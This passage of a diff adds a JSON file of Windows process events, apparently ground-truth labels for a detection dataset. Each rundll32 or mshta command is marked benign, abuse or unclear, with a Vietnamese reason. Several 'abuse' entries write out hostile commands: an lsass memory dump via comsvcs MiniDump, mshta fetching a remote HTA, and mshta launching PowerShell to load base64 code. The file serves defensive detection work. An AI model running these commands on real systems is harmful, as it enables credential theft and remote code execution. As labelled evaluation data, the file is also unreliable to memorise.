+   "reason": "mshta VBScript tải mã qua PowerShell",
+   "command": "mshta.exe  vbscript:CreateObject(\"Wscript.Shell\").Run(\"powershell.exe -noexit -command [Reflection.Assembly]::Load([System.Convert]::FromBase64String((New-Objec"
+  }
+ ],
+ "EX3-S127": [
+  {
+   "guid": "{5A2C5089-2FAF-6007-1EA2-00000000A301}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Server Manager mở hộp thoại IE",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" C:\\Windows\\system32\\iesetup.dll,IEShowHardeningDialog"
+  },
+  {
+   "guid": "{5A2C5089-2FB2-6007-1FA2-00000000A301}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\SysWOW64\\rundll32.exe\" iesetup.dll,IEHardenMachineNow u"
+  },
+  {
+   "guid": "{5A2C5089-2FB2-6007-20A2-00000000A301}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\SysWOW64\\rundll32.exe\" iesetup.dll,IEHardenMachineNow u"
+  }
+ ],
+ "EX3-S129": [
+  {
+   "guid": "{6EDEAD03-E8DE-615E-C001-00000000FD01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{6EDEAD03-E8F7-615E-C201-00000000FD01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  }
+ ],
+ "EX3-S133": [
+  {
+   "guid": "{514edbf6-cb60-6b1f-3e03-00000000b002}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "giả tiến trình cha spoolsv (Atomic Test Harness)",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" shell32.dll,Control_RunDLL appwiz.cpl"
+  }
+ ],
+ "EX3-S152": [
+  {
+   "guid": "{80A11F3A-6A17-6127-F303-00000000F201}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{80A11F3A-6A4D-6127-FC03-00000000F201}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  }
+ ],
+ "EX3-S155": [
+  {
+   "guid": "{8A675139-42FF-5FA5-C106-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S156": [
+  {
+   "guid": "{8A675139-42FF-5FA5-C106-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S157": [
+  {
+   "guid": "{7E531255-41CF-5FCF-0000-0010EBFA2600}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S164": [
+  {
+   "guid": "{A78D3DEB-13BC-6349-F301-000000008302}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "mshta JavaScript ghi trong registry",
+   "command": "mshta  \"javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%%20-nop%%20-Command%%20Write-Host%%20f83a289e-8218-459c-9ddb-ccd3b72c732a;%%20Star"
+  },
+  {
+   "guid": "{A78D3DEB-13C8-6349-F601-000000008302}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "mshta JavaScript ghi trong registry",
+   "command": "mshta  \"javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%%20-nop%%20-Command%%20Write-Host%%20f83a289e-8218-459c-9ddb-ccd3b72c732a;%%20Star"
+  },
+  {
+   "guid": "{A78D3DEB-13ED-6349-0002-000000008302}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "mshta JavaScript ghi trong registry",
+   "command": "mshta  \"javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"calc.exe\",0,true);close();\""
+  },
+  {
+   "guid": "{A78D3DEB-150D-6349-2302-000000008302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S182": [
+  {
+   "guid": "{0309FDEB-F84F-5FA8-EB00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{0309FDEB-F852-5FA8-F000-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{0309FDEB-F852-5FA8-EF00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{0309FDEB-F858-5FA8-FD00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{0309FDEB-F859-5FA8-FF00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{0309FDEB-F9C8-5FA8-4401-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S188": [
+  {
+   "guid": "{6EDEAD03-6091-615D-B702-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S190": [
+  {
+   "guid": "{7E7FFDA1-1966-5FCE-0000-0010BAE70800}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{7E7FFDA1-196C-5FCE-0000-001088E50900}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{7E7FFDA1-196C-5FCE-0000-001030E50900}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{7E7FFDA1-1970-5FCE-0000-001025330A00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{7E7FFDA1-1970-5FCE-0000-00100B280A00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  }
+ ],
+ "EX3-S207": [
+  {
+   "guid": "{B81B27B7-9B00-618E-9041-01000000CA01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "mets.exe sinh rundll32 không tham số",
+   "command": "rundll32.exe"
+  }
+ ],
+ "EX3-S208": [
+  {
+   "guid": "{B81B27B7-651F-619D-6634-01000000CC01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "service sinh rundll32 evil.dll",
+   "command": "C:\\Windows\\system32\\rundll32.exe evil.dll"
+  }
+ ],
+ "EX3-S219": [
+  {
+   "guid": "{5EBD8912-2C61-6154-1D03-00000000FE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S228": [
+  {
+   "guid": "{51A89197-C74A-6552-9A02-000000001E00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {c82192ee-6cb5-4bc0-9ef0-fb818773790a} -Embedding"
+  }
+ ],
+ "EX3-S230": [
+  {
+   "guid": "{B81B27B7-BB9A-61F9-600D-02000000CE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S245": [
+  {
+   "guid": "{8A675139-3BB5-5FA5-9F00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{8A675139-3BB8-5FA5-A300-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8A675139-3BB8-5FA5-A200-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8A675139-3BBF-5FA5-A800-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{8A675139-3BBF-5FA5-A700-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  }
+ ],
+ "EX3-S257": [
+  {
+   "guid": "{8A675139-3BB5-5FA5-9F00-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{8A675139-3BB8-5FA5-A300-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8A675139-3BB8-5FA5-A200-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8A675139-3BBF-5FA5-A800-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{8A675139-3BBF-5FA5-A700-000000008801}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  }
+ ],
+ "EX3-S264": [
+  {
+   "guid": "{4DF467A6-1272-6139-CAD6-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "docusign.cpl trong Temp từ macro",
+   "command": "\"C:\\Windows\\SysWOW64\\rundll32.exe\" \"C:\\Windows\\SysWOW64\\shell32.dll\",#44 c:\\users\\administrator\\appdata\\local\\temp\\docusign.cpl"
+  },
+  {
+   "guid": "{4DF467A6-1272-6139-C9D6-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "docusign.cpl trong Temp từ macro",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" Shell32.dll,Control_RunDLL c:\\users\\administrator\\appdata\\local\\temp\\docusign.cpl"
+  }
+ ],
+ "EX3-S265": [
+  {
+   "guid": "{BEA10069-02B0-6088-132A-00000000BB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Word macro gọi mshta tải HTA",
+   "command": "mshta.exe https://raw.githubusercontent.com/redcanaryco/atomic-red-team/24549e3866407c3080b95b6afebf78e8acd23352/atomics/T1218.005/src/T1218.005.hta"
+  }
+ ],
+ "EX3-S269": [
+  {
+   "guid": "{B0A3CCD1-9146-5FCF-0000-0010F5230900}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{B0A3CCD1-9149-5FCF-0000-0010B7F70900}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{B0A3CCD1-9149-5FCF-0000-00105FF70900}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{B0A3CCD1-914D-5FCF-0000-00103D750A00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{B0A3CCD1-914D-5FCF-0000-0010C75E0A00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{B0A3CCD1-9168-5FCF-0000-001093550F00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S280": [
+  {
+   "guid": "{C2494F38-4405-62E4-EAE0-020000006202}",
+   "binary": "rundll32",
+   "label": "unclear",
+   "reason": "hành vi bình thường của iscsicpl trong kịch bản UAC bypass",
+   "command": "C:\\Windows\\system32\\RunDll32.exe Shell32.dll,Control_RunDLL iscsicpl.dll,,0"
+  },
+  {
+   "guid": "{C2494F38-43FB-62E4-E4E0-020000006202}",
+   "binary": "rundll32",
+   "label": "unclear",
+   "reason": "hành vi bình thường của iscsicpl trong kịch bản UAC bypass",
+   "command": "C:\\Windows\\system32\\RunDll32.exe Shell32.dll,Control_RunDLL iscsicpl.dll,,0"
+  }
+ ],
+ "EX3-S292": [
+  {
+   "guid": "{4DB9351A-A33E-60D3-5806-00000000CF01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "comsvcs MiniDump lsass",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" C:\\windows\\System32\\comsvcs.dll MiniDump 628 C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\lsass-comsvcs.dmp full"
+  }
+ ],
+ "EX3-S310": [
+  {
+   "guid": "{3AAE424D-EB78-630D-3504-000000007502}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {995C996E-D918-4a8c-A302-45719A6F4EA7} -Embedding"
+  }
+ ],
+ "EX3-S315": [
+  {
+   "guid": "{99CEBDD5-B99D-62E7-6C05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{99CEBDD5-B99D-62E7-6B05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{99CEBDD5-B99D-62E7-6A05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{99CEBDD5-B9A3-62E7-6F05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{99CEBDD5-B9A3-62E7-6E05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{99CEBDD5-B9A3-62E7-6D05-000000006A02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  }
+ ],
+ "EX3-S319": [
+  {
+   "guid": "{9531C931-5140-623C-6B05-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{9531C931-5140-623C-6A05-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{9531C931-5141-623C-6F05-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{9531C931-5142-623C-7105-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{9531C931-5142-623C-7005-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{9531C931-514C-623C-7C05-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {9BA05972-F6A8-11CF-A442-00A0C90A8F39} -Embedding"
+  },
+  {
+   "guid": "{9531C931-5164-623C-8805-000000004302}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S322": [
+  {
+   "guid": "{C8F4C507-62B3-6140-FE08-00000000F001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  },
+  {
+   "guid": "{C8F4C507-64D4-6140-5709-00000000F001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{C8F4C507-64D4-6140-5609-00000000F001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{C8F4C507-64D4-6140-5509-00000000F001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  }
+ ],
+ "EX3-S327": [
+  {
+   "guid": "{8D4DD44E-81C8-616D-690A-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  }
+ ],
+ "EX3-S329": [
+  {
+   "guid": "{8D4DD44E-79A5-616D-3909-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{8D4DD44E-79A7-616D-3D09-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8D4DD44E-79A7-616D-3C09-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{8D4DD44E-79AA-616D-4109-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{8D4DD44E-79AB-616D-4209-000000000402}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  }
+ ],
+ "EX3-S331": [
+  {
+   "guid": "{FCCA13C7-380F-63C5-7805-00000000AF02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX3-S338": [
+  {
+   "guid": "{D0132419-132F-614B-9302-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  }
+ ],
+ "EX3-S343": [
+  {
+   "guid": "{DA02E8FA-3385-6238-1F01-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{DA02E8FA-3389-6238-2801-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{DA02E8FA-3389-6238-2701-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{DA02E8FA-338E-6238-2E01-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{DA02E8FA-338F-6238-2F01-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{DA02E8FA-33C0-6238-4501-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{DA02E8FA-33E9-6238-5201-000000004102}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  }
+ ],
+ "EX3-S345": [
+  {
+   "guid": "{51A89197-7DF0-5FB2-0000-0010D6ED2600}",
+   "binary": "rundll32",
+   "label": "benign",
